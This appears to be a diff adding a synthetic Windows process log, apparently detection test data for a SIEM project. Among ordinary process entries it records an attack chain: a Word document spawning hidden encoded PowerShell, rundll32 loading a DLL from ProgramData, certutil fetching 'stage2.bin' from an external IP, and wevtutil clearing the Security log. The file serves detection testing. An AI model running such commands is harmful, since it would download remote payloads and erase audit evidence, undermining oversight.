@@ -1,0 +1,28 @@
+2026-12-30T03:00:01Z host=WIN-SRV-18 user=j.patel pid=1825 parent=explorer.exe proc=OneDrive.exe signer=Microsoft status=OK project=siem-bridge
+2026-12-30T03:00:36Z host=WIN-SRV-18 user=j.patel pid=1844 parent=explorer.exe proc=OneDrive.exe signer=Microsoft status=OK project=siem-bridge
+2026-12-30T03:01:13Z host=WIN-SRV-18 user=j.patel pid=1863 parent=explorer.exe proc=WINWORD.EXE signer=Microsoft status=OK project=siem-bridge
+2026-12-30T03:01:51Z host=WIN-SRV-18 user=j.patel pid=1910 parent=services.exe proc=MsMpEng.exe signer=Microsoft status=OK project=siem-bridge
+2026-12-30T03:02:26Z host=WIN-SRV-18 parent=services.exe proc=monitor_agent.exe signer=Internal msg="heartbeat ok"
+2026-12-30T03:03:04Z host=WIN-SRV-18 user=j.patel pid=1979 parent=explorer.exe proc=EXCEL.EXE signer=Microsoft status=OK project=siem-bridge
+2026-12-30T03:03:41Z host=WIN-SRV-18 user=j.patel pid=2007 parent=code.exe proc=node.exe signer=OpenJS status=OK project=siem-bridge
+2026-12-30T03:04:13Z host=WIN-SRV-18 user=j.patel pid=2028 parent=code.exe proc=git.exe signer=GitForWindows status=OK project=siem-bridge
+2026-12-30T03:04:51Z host=WIN-SRV-18 user=j.patel pid=2051 parent=services.exe proc=SearchIndexer.exe signer=Microsoft status=OK project=siem-bridge
+2026-12-30T03:05:24Z host=WIN-SRV-18 user=j.patel pid=2092 parent=services.exe proc=MsMpEng.exe signer=Microsoft status=OK project=siem-bridge
+2026-12-30T03:06:04Z host=WIN-SRV-18 user=j.patel pid=2123 parent=code.exe proc=python.exe signer=PythonSoftware status=OK project=siem-bridge
+2026-12-30T03:06:36Z host=WIN-SRV-18 parent=helpdesk_script.ps1 proc=whoami.exe signer=Microsoft args="/user"
+2026-12-30T03:07:14Z host=WIN-SRV-18 user=j.patel pid=2179 parent=explorer.exe proc=msedge.exe signer=Microsoft status=OK project=siem-bridge
+2026-12-30T03:07:53Z host=WIN-SRV-18 user=j.patel pid=2223 parent=code.exe proc=git.exe signer=GitForWindows status=OK project=siem-bridge
+2026-12-30T03:08:24Z host=WIN-SRV-18 user=j.patel pid=2236 parent=explorer.exe proc=msedge.exe signer=Microsoft status=OK project=siem-bridge
+2026-12-30T03:09:02Z host=WIN-SRV-18 user=j.patel pid=2271 parent=services.exe proc=MsMpEng.exe signer=Microsoft status=OK project=siem-bridge
+2026-12-30T03:09:36Z host=WIN-SRV-18 parent=winword.exe proc=powershell.exe args="-nop -w hidden -enc <redacted_blob>"
+2026-12-30T03:10:12Z host=WIN-SRV-18 parent=powershell.exe proc=rundll32.exe args="C:\ProgramData\helper.dll,Start"
+2026-12-30T03:10:52Z host=WIN-SRV-18 parent=services.exe proc=monitor_agent.exe signer=Internal msg="heartbeat ok"
+2026-12-30T03:11:24Z host=WIN-SRV-18 parent=cmd.exe proc=certutil.exe args="-urlcache -split -f http://91.214.124.98/stage2.bin"
+2026-12-30T03:12:04Z host=WIN-SRV-18 user=j.patel pid=2423 parent=code.exe proc=git.exe signer=GitForWindows status=OK project=siem-bridge
+2026-12-30T03:12:36Z host=WIN-SRV-18 parent=cmd.exe proc=wevtutil.exe args="wevtutil cl Security"
+2026-12-30T03:13:17Z host=WIN-SRV-18 user=j.patel pid=2483 parent=explorer.exe proc=msedge.exe signer=Microsoft status=OK project=siem-bridge
+2026-12-30T03:13:48Z host=WIN-SRV-18 user=j.patel pid=2529 parent=services.exe proc=MsMpEng.exe signer=Microsoft status=OK project=siem-bridge
+2026-12-30T03:14:28Z host=WIN-SRV-18 user=j.patel pid=2548 parent=explorer.exe proc=Teams.exe signer=Microsoft status=OK project=siem-bridge
+2026-12-30T03:15:02Z host=WIN-SRV-18 parent=services.exe proc=monitor_agent.exe signer=Internal msg="heartbeat ok"
+2026-12-30T03:15:40Z host=WIN-SRV-18 user=j.patel pid=2629 parent=explorer.exe proc=OneDrive.exe signer=Microsoft status=OK project=siem-bridge
+2026-12-30T03:16:13Z host=WIN-SRV-18 user=j.patel pid=2647 parent=explorer.exe proc=code.exe signer=Microsoft status=OK project=siem-bridge
